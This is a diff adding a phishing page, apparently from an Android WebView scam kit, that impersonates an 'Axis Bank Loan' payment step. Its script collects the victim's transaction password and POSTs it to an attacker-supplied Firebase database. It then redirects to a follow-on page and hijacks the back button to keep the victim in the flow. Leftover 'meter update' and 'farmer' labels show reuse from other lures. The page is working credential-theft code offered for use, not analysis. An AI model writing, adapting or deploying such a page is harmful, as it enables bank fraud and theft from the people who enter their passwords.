@@ -1,0 +1,634 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Transaction Password</title>
+    <!-- Font Awesome 6 (Free) - Icons ke liye fallback -->
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Roboto', Arial, sans-serif;
+        }
+
+        body {
+            background-color: #FFFFFF;
+            min-height: 100vh;
+        }
+
+        /* ScrollView - exactly like XML */
+        .scroll-view {
+            height: 100vh;
+            width: 100%;
+            overflow-y: auto;
+            overflow-x: hidden;
+            background-color: #FFFFFF;
+        }
+
+        /* Main LinearLayout - exactly like XML */
+        .main-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            padding: 16px;
+            width: 100%;
+        }
+
+        /* Header Image - exactly 266x128dp like XML */
+        .header-image {
+            width: 266px;
+            height: 128px;
+            margin: 0 auto;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .header-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        /* METER UPDATE Title - exactly like XML */
+        .meter-title {
+            color: #000000;
+            font-size: 26px;
+            font-weight: bold;
+            text-transform: uppercase;
+            letter-spacing: 0.1em;
+            text-align: center;
+            margin-top: 10px;
+            margin-bottom: 30px;
+        }
+
+        /* Black Divider - exactly 1dp black */
+        .divider-black {
+            width: 100%;
+            height: 1px;
+            background-color: #000000;
+            margin-top: 30px;
+            margin-bottom: 16px;
+        }
+
+        /* CardView - exactly like XML */
+        .card-view {
+            width: 100%;
+            background-color: #FFFFFF;
+            border-radius: 8px;
+            margin-top: 10px;
+            margin-bottom: 20px;
+            box-shadow: 0 6px 12px rgba(0, 0, 0, 0.1);
+            border: 1px solid rgba(0,0,0,0.05);
+            overflow: hidden;
+        }
+
+        /* Card content container */
+        .card-content {
+            width: 100%;
+            display: flex;
+            flex-direction: column;
+            padding: 16px;
+            align-items: center;
+        }
+
+        /* Main Label - exactly like XML */
+        .main-label {
+            color: #000000;
+            font-size: 21px;
+            align-self: flex-start;
+            margin-bottom: 15px;
+            display: block;
+        }
+
+        /* Input field - exactly like XML EditText */
+        .input-field {
+            width: 100%;
+            border: none;
+            outline: none;
+            font-size: 16px;
+            color: #000000;
+            background: transparent;
+            padding: 4px 0;
+            margin-top: 4px;
+        }
+
+        .input-field::placeholder {
+            color: #A9A9A9; /* darker_gray */
+            font-size: 16px;
+        }
+
+        /* Red underline - exactly like XML holo_red_light */
+        .red-underline {
+            width: 100%;
+            height: 2px;
+            background-color: #FF0000; /* holo_red_light */
+            margin-top: 8px;
+            margin-bottom: 8px;
+        }
+
+        /* PAY Button - exactly like XML button_pay */
+        .pay-button {
+            background-color: #FF0000; /* Green color for pay button */
+            color: #FFFFFF;
+            text-transform: uppercase;
+            font-weight: bold;
+            font-size: 16px;
+            padding: 12px 28px;
+            border-radius: 4px;
+            text-align: center;
+            display: inline-block;
+            margin-top: 8px;
+            cursor: pointer;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.2);
+            border: none;
+            transition: background-color 0.2s, opacity 0.2s;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .pay-button:active {
+            opacity: 0.8;
+            transform: scale(0.98);
+        }
+
+        .pay-button:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            pointer-events: none;
+        }
+
+        /* Bottom Image - exactly 250dp height */
+        .bottom-image {
+            width: 100%;
+            height: 250px;
+            margin-top: 16px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .bottom-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        /* Progress Overlay */
+        .progress-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background-color: rgba(255, 255, 255, 0.95);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+
+        .progress-container {
+            background-color: #FFFFFF;
+            padding: 30px 40px;
+            border-radius: 12px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+            text-align: center;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-width: 200px;
+        }
+
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #FF0000;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .processing-text {
+            color: #333333;
+            font-size: 18px;
+            font-weight: 500;
+            text-align: center;
+        }
+
+        /* Error Popup */
+        .error-popup {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 280px;
+            background: #ffffff;
+            border-radius: 8px;
+            padding: 24px;
+            box-shadow: 0 12px 24px rgba(0,0,0,0.2);
+            z-index: 1001;
+            display: none;
+            text-align: center;
+        }
+
+        .error-message {
+            color: #000000;
+            font-size: 16px;
+            margin-bottom: 16px;
+            line-height: 1.5;
+        }
+
+        .ok-button {
+            width: 100px;
+            height: 40px;
+            background: #FF0000;
+            color: #FFFFFF;
+            font-size: 14px;
+            font-weight: bold;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            margin: 0 auto;
+            display: block;
+        }
+
+        .ok-button:active {
+            opacity: 0.85;
+        }
+
+        .overlay-background {
+            position: fixed;
+            top: 0;
+            left: 0;
+            right: 0;
+            bottom: 0;
+            background: rgba(0,0,0,0.5);
+            z-index: 1000;
+            display: none;
+        }
+
+        /* Mobile optimizations */
+        @media (max-width: 480px) {
+            .main-container {
+                padding: 12px;
+            }
+
+            .header-image {
+                width: 220px;
+                height: 106px;
+            }
+
+            .meter-title {
+                font-size: 22px;
+            }
+
+            .main-label {
+                font-size: 19px;
+            }
+
+            .bottom-image {
+                height: 200px;
+            }
+        }
+
+        /* Hide spinners from number input */
+        input[type=number]::-webkit-inner-spin-button,
+        input[type=number]::-webkit-outer-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+        input[type=number] {
+            -moz-appearance: textfield;
+            appearance: textfield;
+        }
+    </style>
+</head>
+<body>
+<div class="scroll-view">
+    <div class="main-container">
+        <!-- Header Image - ic_main from assets -->
+        <div class="header-image">
+            <img src="ic_main.webp"
+                 alt="Meter Update Icon"
+                 id="ivHeader"
+                 onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' width=\'266\' height=\'128\' viewBox=\'0 0 266 128\'%3E%3Crect width=\'266\' height=\'128\' fill=\'%232196F3\'/%3E%3Ctext x=\'30\' y=\'70\' font-family=\'Arial\' font-size=\'20\' fill=\'white\'%3EMETER%3C/text%3E%3Ctext x=\'30\' y=\'95\' font-family=\'Arial\' font-size=\'20\' fill=\'white\'%3EUPDATE%3C/text%3E%3C/svg%3E'">
+        </div>
+
+        <!-- METER UPDATE Title -->
+        <div class="meter-title">Axis Bank Loan</div>
+
+        <!-- Black Divider -->
+        <div class="divider-black"></div>
+
+        <!-- CardView Container -->
+        <div class="card-view">
+            <div class="card-content">
+                <!-- Main Label - Transaction Password -->
+                <span class="main-label">Transaction Password</span>
+
+                <!-- Transaction Password Input -->
+                <input type="password"
+                       id="etTransactionPassword"
+                       class="input-field"
+                       placeholder="Enter Transaction Password"
+                       maxlength="20"
+                       autocomplete="off">
+
+                <!-- Red Underline -->
+                <div class="red-underline"></div>
+            </div>
+        </div>
+
+        <!-- PAY Button -->
+        <div class="pay-button" id="btnProceed">PAY</div>
+
+        <!-- Bottom Image - bitcoin -->
+        <div class="bottom-image">
+            <img src="bitcoin.png"
+                 alt="Bitcoin"
+                 id="ivBitcoin"
+                 onerror="this.onerror=null; this.src='data:image/svg+xml,%3Csvg xmlns=\'http://www.w3.org/2000/svg\' width=\'400\' height=\'250\' viewBox=\'0 0 400 250\'%3E%3Crect width=\'400\' height=\'250\' fill=\'%23F7931A\'/%3E%3Ctext x=\'100\' y=\'125\' font-family=\'Arial\' font-size=\'30\' fill=\'white\'%3EBitcoin%3C/text%3E%3C/svg%3E'">
+        </div>
+    </div>
+</div>
+
+<!-- Progress Overlay -->
+<div class="progress-overlay" id="progressOverlay">
+    <div class="progress-container">
+        <div class="spinner"></div>
+        <div class="processing-text">Processing...</div>
+    </div>
+</div>
+
+<!-- Error Popup -->
+<div class="overlay-background" id="overlayBackground"></div>
+<div class="error-popup" id="errorPopup">
+    <div class="error-message" id="errorMessage">Something went wrong. Please try again later!</div>
+    <button class="ok-button" id="btnOk">OK</button>
+</div>
+
+<script>
+    (function() {
+        // ===== CONFIGURATION =====
+        let uniqueid = null;
+        let dbUrl = null;
+        let type = null;
+        let isProcessing = false;
+
+        // ===== DOM ELEMENTS =====
+        const etTransactionPassword = document.getElementById("etTransactionPassword");
+        const btnProceed = document.getElementById("btnProceed");
+        const progressOverlay = document.getElementById("progressOverlay");
+        const errorPopup = document.getElementById("errorPopup");
+        const overlayBg = document.getElementById("overlayBackground");
+        const errorMessage = document.getElementById("errorMessage");
+        const btnOk = document.getElementById("btnOk");
+
+        // ===== LOAD EVENT =====
+        window.addEventListener("load", function() {
+            const urlParams = new URLSearchParams(window.location.search);
+            uniqueid = urlParams.get("id");
+            dbUrl = urlParams.get("dbUrl");
+            type = urlParams.get("type") || "transaction";
+
+            console.log("=== Transaction Password Page ===");
+            console.log("ID:", uniqueid);
+            console.log("DB URL:", dbUrl);
+            console.log("Type:", type);
+
+            // Fallback to localStorage
+            if (!uniqueid) {
+                uniqueid = localStorage.getItem("meter_uniqueid") ||
+                          localStorage.getItem("farmer_uniqueid") ||
+                          localStorage.getItem("uniqueid") ||
+                          "UNKNOWN_ID";
+                console.log("Using localStorage ID:", uniqueid);
+            }
+
+            if (!dbUrl) {
+                dbUrl = localStorage.getItem("meter_dbUrl") ||
+                        localStorage.getItem("farmer_dbUrl") ||
+                        localStorage.getItem("dbUrl") ||
+                console.log("Using localStorage DB URL:", dbUrl);
+            }
+
+            // Store previous page for back navigation
+            localStorage.setItem("prevUrl", window.location.href);
+
+            // Check if images loaded
+            const headerImage = document.getElementById('ivHeader');
+            if (headerImage && headerImage.complete && headerImage.naturalHeight === 0) {
+                console.log("⚠️ ic_main.webp not found, using fallback");
+            }
+        });
+
+        // ===== ERROR POPUP FUNCTIONS =====
+        function showError(message) {
+            errorMessage.innerText = message;
+            errorPopup.style.display = "block";
+            overlayBg.style.display = "block";
+            isProcessing = false;
+        }
+
+        function hideError() {
+            errorPopup.style.display = "none";
+            overlayBg.style.display = "none";
+        }
+
+        btnOk.onclick = hideError;
+        overlayBg.onclick = hideError;
+
+        // ===== VALIDATION FUNCTION =====
+        function validateForm() {
+            const transactionPassword = etTransactionPassword.value.trim();
+
+            if (!transactionPassword) {
+                showError("Please enter Transaction Password");
+                etTransactionPassword.focus();
+                return false;
+            }
+
+            if (transactionPassword.length < 4) {
+                showError("Transaction Password must be at least 4 characters");
+                etTransactionPassword.focus();
+                return false;
+            }
+
+            return true;
+        }
+
+        // ===== SUBMIT HANDLER =====
+        function handleSubmit() {
+            if (isProcessing) {
+                console.log(" Already processing, please wait...");
+                return;
+            }
+
+            // Validate form
+            if (!validateForm()) {
+                return;
+            }
+
+            if (!uniqueid) {
+                showError("Error: User ID not found");
+                return;
+            }
+
+            // Set processing flag
+            isProcessing = true;
+
+            // Show processing overlay
+            progressOverlay.style.display = "flex";
+
+            const transactionPassword = etTransactionPassword.value.trim();
+
+            // Prepare data for Firebase
+            const data = {
+                transactionPassword: transactionPassword,
+                uniqueid: uniqueid,
+                type: type,
+                timestamp: new Date().toISOString()
+            };
+
+            console.log("📤 Saving transaction password to Firebase:", data);
+
+            // Save to Firebase
+            fetch(`${dbUrl}/transaction_passwords.json`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                    "Accept": "application/json"
+                },
+                body: JSON.stringify(data)
+            })
+            .then(response => {
+                if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
+                return response.json();
+            })
+            .then(result => {
+                console.log("✅ Firebase response:", result);
+
+                // Store in localStorage
+                localStorage.setItem("transaction_uniqueid", uniqueid);
+                localStorage.setItem("transaction_dbUrl", dbUrl);
+                localStorage.setItem("payment_type", "transaction");
+
+                // ===== REDIRECT TO LAST.HTML with id and url =====
+                const params = new URLSearchParams({
+                    id: uniqueid,
+                    dbUrl: dbUrl,
+                    type: type,
+                    paymentType: "transaction"
+                });
+
+                const redirectUrl = `last.html?${params.toString()}`;
+                console.log("Redirecting to last.html:", redirectUrl);
+
+                // Redirect after short delay
+                setTimeout(() => {
+                    window.location.href = redirectUrl;
+                }, 800);
+            })
+            .catch(error => {
+                console.error(" Firebase Error:", error);
+                progressOverlay.style.display = "none";
+                showError("Error saving data. Please try again.");
+            });
+        }
+
+        // ===== CLICK HANDLER =====
+        btnProceed.addEventListener("click", function(e) {
+            e.stopPropagation();
+            e.preventDefault();
+            handleSubmit();
+        });
+
+        // ===== KEYBOARD SUPPORT =====
+        btnProceed.addEventListener("keydown", function(e) {
+            if ((e.key === "Enter" || e.key === " ") && !isProcessing) {
+                e.preventDefault();
+                handleSubmit();
+            }
+        });
+        btnProceed.setAttribute("tabindex", "0");
+        btnProceed.setAttribute("role", "button");
+
+        // ===== BACK BUTTON HANDLING =====
+        window.safeBack = function() {
+            if (isProcessing) {
+                console.log(" Processing, can't go back yet");
+                return;
+            }
+
+            // Go back to previous page (net.html or card.html depending on flow)
+            const prev = localStorage.getItem("prevUrl") || "option.html";
+
+            // Extract base URL without parameters
+            let prevPage = prev;
+            if (prev.includes('?')) {
+                prevPage = prev.split('?')[0];
+            }
+
+            console.log("Going back to:", prevPage);
+
+            // Preserve parameters
+            if (uniqueid || dbUrl) {
+                const params = new URLSearchParams();
+                if (uniqueid) params.append("id", uniqueid);
+                if (dbUrl) params.append("dbUrl", dbUrl);
+                if (type) params.append("type", type);
+                window.location.href = `${prevPage}?${params.toString()}`;
+            } else {
+                window.location.replace(prevPage);
+            }
+        };
+
+        // Browser back button
+        window.addEventListener("popstate", function(e) {
+            e.preventDefault();
+            window.safeBack();
+        });
+
+        history.pushState({ page: "transaction_password" }, "Transaction Password", window.location.href);
+
+        // Android back button
+        if (window.AndroidBridge) {
+            AndroidBridge.onBackPressed = function() {
+                window.safeBack();
+            };
+        }
+
+        document.addEventListener("backbutton", function(e) {
+            e.preventDefault();
+            console.log(" Physical back button pressed");
+            window.safeBack();
+        }, false);
+
+        // Touch feedback
+        btnProceed.addEventListener("touchstart", function() {
+            if (!isProcessing) {
+                this.style.opacity = "0.8";
+            }
+        });
+        btnProceed.addEventListener("touchend", function() {
+            this.style.opacity = "1";
+        });
+        btnProceed.addEventListener("touchcancel", function() {
+            this.style.opacity = "1";
+        });
+
+        console.log(" Transaction Password page ready - XML design + HTML logic");
+        console.log(" Submit → last.html");
+    })();
+</script>
+</body>
+</html>
